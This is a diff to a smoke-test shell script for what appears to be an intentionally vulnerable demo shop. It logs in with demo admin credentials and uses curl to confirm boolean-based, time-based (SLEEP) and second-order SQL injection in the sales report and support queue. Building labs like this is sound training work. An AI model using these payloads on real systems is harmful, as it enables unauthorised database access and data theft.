@@ -152,6 +152,42 @@ if [ -n "${SMOKE_IMAGE:-}" ]; then
         --data 'username=manager&password=catalog-demo-74' "$BASE_URL/admin/login.php")"
     test "$login_status" = "302"
 
+    echo 'Checking normal monthly sales report'
+    normal_report="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
+        --data-urlencode 'email=taylor@example.test' "$BASE_URL/admin/sales-report.php")"
+    printf '%s' "$normal_report" | grep -Fq '2 orders matched'
+    printf '%s' "$normal_report" | grep -Fq '$183.00'
+
+    echo 'Checking Boolean-based blind SQL injection in sales report'
+    true_report="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
+        --data-urlencode "email=nobody@example.test' OR '1'='1" "$BASE_URL/admin/sales-report.php")"
+    false_report="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
+        --data-urlencode "email=nobody@example.test' OR '1'='2" "$BASE_URL/admin/sales-report.php")"
+    printf '%s' "$true_report" | grep -Fq '3 orders matched'
+    printf '%s' "$false_report" | grep -Fq '0 orders matched'
+
+    echo 'Checking Time-based blind SQL injection in sales report'
+    time_payload="nobody@example.test' OR IF(1=1,SLEEP(1),0)) -- -"
+    delayed_seconds="$(curl --silent --show-error --output /dev/null --write-out '%{time_total}' --max-time 8 \
+        --get --cookie "$COOKIE_JAR" --data-urlencode "email=$time_payload" \
+        "$BASE_URL/admin/sales-report.php")"
+    awk -v elapsed="$delayed_seconds" 'BEGIN { if (elapsed < 0.8) exit 1 }'
+
+    echo 'Checking support request is stored before the second-order query'
+    support_payload="unknown@example.test' OR '1'='1"
+    support_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
+        --data-urlencode "email=$support_payload" \
+        --data-urlencode 'order_number=NS-ORD-2026-9999' \
+        --data-urlencode 'subject=Delivery question' \
+        --data-urlencode 'message=Please check the delivery status.' \
+        "$BASE_URL/support.php")"
+    test "$support_status" = "302"
+
+    echo 'Checking second-order SQL injection in the staff support queue'
+    support_queue="$(curl --fail --silent --show-error --cookie "$COOKIE_JAR" "$BASE_URL/admin/support-queue.php")"
+    printf '%s' "$support_queue" | grep -Fq "unknown@example.test&#039; OR &#039;1&#039;=&#039;1"
+    printf '%s' "$support_queue" | grep -Fq 'Linked customer: Taylor Reed'
+
     echo 'Checking the default Twig email template'
     email_default="$(curl --fail --silent --show-error --cookie "$COOKIE_JAR" --cookie-jar "$COOKIE_JAR" "$BASE_URL/admin/email-preview.php")"
     printf '%s' "$email_default" | grep -Fq 'Hello Taylor Reed'
